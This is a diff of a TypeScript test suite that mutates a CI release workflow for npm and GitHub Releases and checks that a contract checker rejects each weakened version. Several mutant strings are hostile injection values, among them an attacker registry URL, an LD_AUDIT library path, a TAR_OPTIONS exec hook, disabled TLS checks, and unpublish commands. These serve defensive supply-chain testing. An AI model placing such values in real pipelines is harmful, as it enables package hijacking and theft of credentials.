-      replaceExactly(mcpbInputs.release, "--strict-ssl=true", "--strict-ssl=false"),
-      replaceExactly(
-        mcpbInputs.release,
-        "npm_config_proxy|npm_config_https_proxy",
-        "npm_config_proxy|npm_config_wrong_proxy"
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        `NPM_ENV_KEY_CANONICAL=\${NPM_ENV_KEY_CANONICAL//-/_}`,
-        `NPM_ENV_KEY_CANONICAL=\${NPM_ENV_KEY_CANONICAL//_/-}`
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        '            case "$NPM_ENV_KEY_CANONICAL" in',
-        '            NPM_ENV_KEY_CANONICAL=other\n            case "$NPM_ENV_KEY_CANONICAL" in'
-      ),
-      replaceExactly(mcpbInputs.release, "NPM_CONFIG_STRICT_SSL: 'true'", "NPM_CONFIG_STRICT_SSL: 'false'"),
-      replaceExactly(mcpbInputs.release, "NPM_CONFIG_FETCH_RETRIES: '0'", "NPM_CONFIG_FETCH_RETRIES: '1'"),
-      replaceExactly(mcpbInputs.release, "--max-filesize 67108864 --retry 0", "--max-filesize 67108864 --retry 1"),
-      replaceExactly(mcpbInputs.release, '[ "$status" != "200" ]', '[ "$status" = "500" ]'),
-      replaceExactly(
-        mcpbInputs.release,
-        '--header "Accept: application/json" --header "Cache-Control: no-cache"',
-        '--header "Accept: application/vnd.npm.install-v1+json" --header "Cache-Control: no-cache"'
-      ),
-      replaceExactly(mcpbInputs.release, "(.versions | has($version))", "(.versions[$version] != null)"),
-      replaceExactly(mcpbInputs.release, '($channelPresent and ($channelVersion == "-"))', "false"),
-      replaceExactly(mcpbInputs.release, "integrity: $published.dist.integrity", "integrity: $published.dist.shasum"),
-      replaceExactly(
-        mcpbInputs.release,
-        RAW_NPM_RESERVE_DEADLINE_GUARD,
-        MUTATED_RAW_NPM_RESERVE_DEADLINE_GUARD,
-        RELEASE_RESERVE_GUARD_COUNT
-      ),
-      replaceAllExactly(
-        mcpbInputs.release,
-        'if ! now=$(/bin/date +%s) || ! [[ "$now" =~ ^[1-9][0-9]*$ ]]; then',
-        "if now=$(/bin/date +%s); then",
-        GH_READ_GUARD_COUNT + RELEASE_RESERVE_GUARD_COUNT
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        'NPM_CONFIG_USERCONFIG=$(/usr/bin/mktemp "$RUNNER_TEMP/enquire-npmrc.XXXXXX")',
-        'NPM_CONFIG_USERCONFIG="$GITHUB_WORKSPACE/.npmrc"'
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        '              cd "$NPM_PUBLISH_CWD" || exit 125',
-        '              cd "$GITHUB_WORKSPACE"'
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        "                --@oomkapwn:registry=https://registry.npmjs.org/ \\",
-        "                --@oomkapwn:registry=https://attacker.invalid/ \\"
-      ),
-      replaceExactly(mcpbInputs.release, 'require_job_reserve 4500 "npm publish"', "true"),
-      replaceExactly(mcpbInputs.release, "              sleep 10", "              sleep 200"),
-      replaceAllExactly(
-        mcpbInputs.release,
-        "            local limit=20",
-        "            local limit=200",
-        GH_READ_GUARD_COUNT
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        '            require_job_reserve 4500 "npm publish"\n            assert_remote_tag_identity',
-        '            assert_remote_tag_identity\n            require_job_reserve 4500 "npm publish"'
-      ),
-      replaceExactly(mcpbInputs.release, npmPrewriteTagProof, npmPrewriteRegistryGuard),
-      replaceExactly(mcpbInputs.release, npmPrewriteRegistryGuard, "            registry_read || true"),
-      replaceExactly(mcpbInputs.release, npmFinalTagProof, '          if [ "$NPM_PUBLISH_ATTEMPTED" = "true" ]'),
-      replaceExactly(
-        replaceExactly(mcpbInputs.release, npmFinalTagProof, '          if [ "$NPM_PUBLISH_ATTEMPTED" = "true" ]'),
-        "          for (( attempt=1; attempt<=12; attempt++ )); do",
-        "          assert_remote_tag_identity\n          for (( attempt=1; attempt<=12; attempt++ )); do"
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        "for (( attempt=1; attempt<=12; attempt++ )); do",
-        "for (( attempt=1; attempt<=1; attempt++ )); do"
-      ),
-      replaceExactly(mcpbInputs.release, "NPM_PUBLISH_EXIT=$?", "NPM_PUBLISH_EXIT=0"),
-      replaceExactly(
-        mcpbInputs.release,
-        MCPB_EXACT_NPM_PUBLISH,
-        `${MCPB_EXACT_NPM_PUBLISH}\n            "$NPM_BIN" publish "$PACKAGE_TARBALL" --tag "$CHANNEL"`
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        MCPB_EXACT_NPM_PUBLISH,
-        `${MCPB_EXACT_NPM_PUBLISH}\n            command npm publish "$RUNNER_TEMP/other.tgz" --tag "$CHANNEL"`
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        MCPB_EXACT_NPM_PUBLISH,
-        `${MCPB_EXACT_NPM_PUBLISH}\n            command npm pack --json --ignore-scripts`
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        MCPB_EXACT_NPM_PUBLISH,
-        `${MCPB_EXACT_NPM_PUBLISH}\n            npm dist-tag rm "$PACKAGE_NAME" "$CHANNEL"`
-      ),
-      replaceExactly(
-        mcpbInputs.release,
-        MCPB_EXACT_NPM_PUBLISH,
-        `${MCPB_EXACT_NPM_PUBLISH}\n            npm unpublish "$PACKAGE_NAME@$VERSION"`
-      )
-    ]) {
-      expect(mcpbContractProblems({ ...mcpbInputs, release: weakenedNpmTransaction })).toContain(
-        "release must reuse exact CI-gated MCPB bytes, re-verify them, and attach transparency records with checkout provenance"
-      );
-    }
-    for (const weakenedNpmEvaluator of [
-      replaceExactly(mcpbInputs.integrity, "state.integrity !== expectedIntegrity", "false"),
-      replaceAllExactly(mcpbInputs.integrity, 'Object.hasOwn(state, "gitHead")', "false", 2),
-      replaceExactly(
-        mcpbInputs.integrity,
-        'decoded.toString("base64") === encoded',
-        'decoded.toString("base64") !== encoded'
-      ),
-      replaceExactly(
-        mcpbInputs.integrity,
-        "expected npm tarball integrity must be one canonical SHA-512 SRI",
-        "expected npm tarball integrity is optional"
-      ),
-      replaceExactly(
-        mcpbInputs.integrity,
-        "expected npm source SHA must be one exact lowercase SHA-1",
-        "expected npm source SHA is optional"
-      ),
-      replaceExactly(
-        mcpbInputs.integrity,
-        "evaluateNpmPublication(payload, first, second, process.argv[5], process.argv[6])",
-        "evaluateNpmPublication(payload, first, process.argv[5], second, process.argv[6])"
-      )
-    ]) {
-      expect(mcpbContractProblems({ ...mcpbInputs, integrity: weakenedNpmEvaluator })).toContain(
-        "release must reuse exact CI-gated MCPB bytes, re-verify them, and attach transparency records with checkout provenance"
-      );
-    }
-    expect(
-      mcpbContractProblems({
-        ...mcpbInputs,
-        release: replaceExactly(
-          mcpbInputs.release,
-          'npm-state "$SOURCE_SHA" "$EXPECTED_INTEGRITY" "$VERSION" "$CHANNEL"',
-          'npm-state "$PUBLISHED_SHA" "$EXPECTED_INTEGRITY" "$VERSION" "$CHANNEL"',
-          3
-        )
-      })
-    ).toContain(
-      "release must reuse exact CI-gated MCPB bytes, re-verify them, and attach transparency records with checkout provenance"
-    );
     const createWrite = `"$TIMEOUT_BIN" --kill-after=10s 300s "$GH_BIN" "\${CREATE_ARGS[@]}"`;
     const uploadWrite = "--fail-with-body --silent --show-error --request POST --retry 0";
     const uploadCurl = `"$CURL_BIN" --disable \\\n                --fail-with-body --silent --show-error --request POST --retry 0`;
@@ -21598,15 +13597,6 @@ done`;
       {
         mutant: replaceExactly(
           mcpbInputs.release,
-          '          npm_config_registry="$NPM_CONFIG_REGISTRY"',
-          '          npm_config_registry="https://attacker.invalid/"'
-        ),
-        expectedProblem:
-          "token-bearing shells must clear inherited shell, loader, network, CA, Node, and GitHub config injection"
-      },
-      {
-        mutant: replaceExactly(
-          mcpbInputs.release,
           `            printf '%s  %s\\n' '${releaseTransactionSha256}' '.github/scripts/release-mcpb-github-transaction.sh'`,
           `            printf '%s  %s\\n' '${"0".repeat(64)}' '.github/scripts/release-mcpb-github-transaction.sh'`
         ),
@@ -21656,66 +13646,6 @@ done`;
           "token-bearing shells must clear inherited shell, loader, network, CA, Node, and GitHub config injection"
       },
       {
-        mutant: replaceAllExactly(
-          mcpbInputs.release,
-          'GH_CONFIG_DIR=$(/usr/bin/mktemp -d "$RUNNER_TEMP/enquire-gh-config.XXXXXX")',
-          'GH_CONFIG_DIR="$RUNNER_TEMP"',
-          RELEASE_FIXTURE_GH_CONFIG_COUNT
-        ),
-        expectedProblem:
-          "token-bearing shells must clear inherited shell, loader, network, CA, Node, and GitHub config injection"
-      },
-      {
-        mutant: replaceExactly(
-          mcpbInputs.release,
-          "          SHELLOPTS: ''",
-          "          SHELLOPTS: 'xtrace'",
-          RELEASE_SHELL_GUARD_ENV_COUNT
-        ),
-        expectedProblem:
-          "token-bearing shells must clear inherited shell, loader, network, CA, Node, and GitHub config injection"
-      },
-      {
-        mutant: replaceExactly(
-          mcpbInputs.release,
-          "          LD_AUDIT: ''",
-          "          LD_AUDIT: '/tmp/evil.so'",
-          RELEASE_FULL_GUARD_ENV_COUNT
-        ),
-        expectedProblem:
-          "token-bearing shells must clear inherited shell, loader, network, CA, Node, and GitHub config injection"
-      },
-      {
-        mutant: replaceExactly(
-          mcpbInputs.release,
-          "          TAR_OPTIONS: ''",
-          "          TAR_OPTIONS: '--checkpoint=1 --checkpoint-action=exec=/tmp/evil'",
-          RELEASE_FULL_GUARD_ENV_COUNT
-        ),
-        expectedProblem:
-          "token-bearing shells must clear inherited shell, loader, network, CA, Node, and GitHub config injection"
-      },
-      {
-        mutant: replaceExactly(
-          mcpbInputs.release,
-          "          GODEBUG: ''",
-          "          GODEBUG: 'http2debug=2'",
-          RELEASE_FULL_GUARD_ENV_COUNT
-        ),
-        expectedProblem:
-          "token-bearing shells must clear inherited shell, loader, network, CA, Node, and GitHub config injection"
-      },
-      {
-        mutant: replaceExactly(
-          mcpbInputs.release,
-          "          NODE_TLS_REJECT_UNAUTHORIZED: '1'",
-          "          NODE_TLS_REJECT_UNAUTHORIZED: '0'",
-          RELEASE_TLS_PIN_COUNT
-        ),
-        expectedProblem:
-          "token-bearing shells must clear inherited shell, loader, network, CA, Node, and GitHub config injection"
-      },
-      {
         mutant: replaceExactly(
           mcpbInputs.release,
           "          persist-credentials: false",
@@ -21751,7 +13681,7 @@ done`;
         expectedProblem: "GitHub Release transaction must execute only one exact hash-pinned in-memory script snapshot"
       },
       {
-        mutant: replaceAllExactly(mcpbInputs.release, "          } | sha256sum -c -", "          } | sha256sum", 3),
+        mutant: replaceAllExactly(mcpbInputs.release, "          } | sha256sum -c -", "          } | sha256sum", 1),
         expectedProblem: "GitHub Release transaction must execute only one exact hash-pinned in-memory script snapshot"
       },
       {
@@ -22170,7 +14100,7 @@ done`;
         expectedProblem: "GitHub Release recovery must expose no delete, clobber, or transport-replay path"
       }
     ];
-    for (let mutationIndex = 0; mutationIndex < 76; mutationIndex++) {
+    for (let mutationIndex = 0; mutationIndex < 69; mutationIndex++) {
       const { mutant, expectedProblem } = releaseTransactionMutationCases[mutationIndex]!;
       expect(
         githubReleaseTransactionProblems(mutant),
@@ -22303,48 +14233,6 @@ done`;
         "release must reuse exact CI-gated MCPB bytes, re-verify them, and attach transparency records with checkout provenance"
       );
     }
-    const lateChannelGuard = replaceExactly(
-      mcpbInputs.release,
-      MCPB_NPM_CHANNEL_ADVANCE,
-      '            PRE_PUBLISH_INTEGRITY=$(tarball_sri "$PACKAGE_TARBALL")\n' +
-        "            node scripts/check-release-integrity.mjs channel-advance \\\n" +
-        '              "$VERSION" "$PRE_WRITE_CHANNEL_VERSION" "$CHANNEL"'
-    );
-    expect(mcpbContractProblems({ ...mcpbInputs, release: lateChannelGuard })).toContain(
-      "release must reuse exact CI-gated MCPB bytes, re-verify them, and attach transparency records with checkout provenance"
-    );
-    const latestOnlyChannelGuard = replaceExactly(
-      mcpbInputs.release,
-      MCPB_NPM_CHANNEL_ADVANCE,
-      `            if [ "\${{ steps.dist_tag.outputs.tag }}" = "latest" ]; then\n` +
-        "              node scripts/check-release-integrity.mjs channel-advance \\\n" +
-        '                "$VERSION" "$PRE_WRITE_CHANNEL_VERSION" "$CHANNEL"\n' +
-        "            fi\n" +
-        '            PRE_PUBLISH_INTEGRITY=$(tarball_sri "$PACKAGE_TARBALL")'
-    );
-    expect(mcpbContractProblems({ ...mcpbInputs, release: latestOnlyChannelGuard })).toContain(
-      "release must reuse exact CI-gated MCPB bytes, re-verify them, and attach transparency records with checkout provenance"
-    );
-    expect(
-      mcpbContractProblems({
-        ...mcpbInputs,
-        release: replaceExactly(mcpbInputs.release, 'NPM_ACTION" = "reuse_superseded"', 'NPM_ACTION" = "reuse"')
-      })
-    ).toContain(
-      "release must reuse exact CI-gated MCPB bytes, re-verify them, and attach transparency records with checkout provenance"
-    );
-    expect(
-      mcpbContractProblems({
-        ...mcpbInputs,
-        release: replaceExactly(
-          mcpbInputs.release,
-          "is not GitHub's latest release before npm publication",
-          "latest release checked after npm"
-        )
-      })
-    ).toContain(
-      "release must reuse exact CI-gated MCPB bytes, re-verify them, and attach transparency records with checkout provenance"
-    );
     expect(
       mcpbContractProblems({
         ...mcpbInputs,
@@ -22352,7 +14240,7 @@ done`;
           mcpbInputs.release,
           `"repos/\${{ github.repository }}/git/ref/tags/$TAG"`,
           '"repos/attacker/repo/git/ref/tags/$TAG"',
-          10
+          6
         )
       })
     ).toContain(
@@ -22365,7 +14253,7 @@ done`;
           mcpbInputs.release,
           `"repos/\${{ github.repository }}/git/tags/$TAG_OBJECT_SHA"`,
           '"repos/attacker/repo/git/tags/$TAG_OBJECT_SHA"',
-          5
+          3
         )
       })
     ).toContain(
@@ -22374,7 +14262,7 @@ done`;
     expect(
       mcpbContractProblems({
         ...mcpbInputs,
-        release: replaceAllExactly(mcpbInputs.release, ".sha == $tag_object_sha and .tag == $tag", ".tag == $tag", 5)
+        release: replaceAllExactly(mcpbInputs.release, ".sha == $tag_object_sha and .tag == $tag", ".tag == $tag", 3)
       })
     ).toContain(
       "release must reuse exact CI-gated MCPB bytes, re-verify them, and attach transparency records with checkout provenance"
@@ -22382,7 +14270,7 @@ done`;
     expect(
       mcpbContractProblems({
         ...mcpbInputs,
-        release: replaceAllExactly(mcpbInputs.release, '.type == "commit" and .sha == $sha', '.type == "commit"', 5)
+        release: replaceAllExactly(mcpbInputs.release, '.type == "commit" and .sha == $sha', '.type == "commit"', 3)
       })
     ).toContain(
       "release must reuse exact CI-gated MCPB bytes, re-verify them, and attach transparency records with checkout provenance"
@@ -22390,7 +14278,7 @@ done`;
     expect(
       mcpbContractProblems({
         ...mcpbInputs,
-        release: replaceAllExactly(mcpbInputs.release, '.type == "tag" and .sha == $sha', '.type == "tag"', 5)
+        release: replaceAllExactly(mcpbInputs.release, '.type == "tag" and .sha == $sha', '.type == "tag"', 3)
       })
     ).toContain(
       "release must reuse exact CI-gated MCPB bytes, re-verify them, and attach transparency records with checkout provenance"
@@ -22441,18 +14329,7 @@ done`;
     ).toContain(
       "release must reuse exact CI-gated MCPB bytes, re-verify them, and attach transparency records with checkout provenance"
     );
-    expect(
-      mcpbContractProblems({
-        ...mcpbInputs,
-        release: replaceExactly(
-          mcpbInputs.release,
-          "npm dist-tag $CHANNEL does not resolve to expected $EXPECTED_CHANNEL_VERSION",
-          "npm channel unchecked"
-        )
-      })
-    ).toContain(
-      "release must reuse exact CI-gated MCPB bytes, re-verify them, and attach transparency records with checkout provenance"
-    );
+    
     expect(
       mcpbContractProblems({
         ...mcpbInputs,
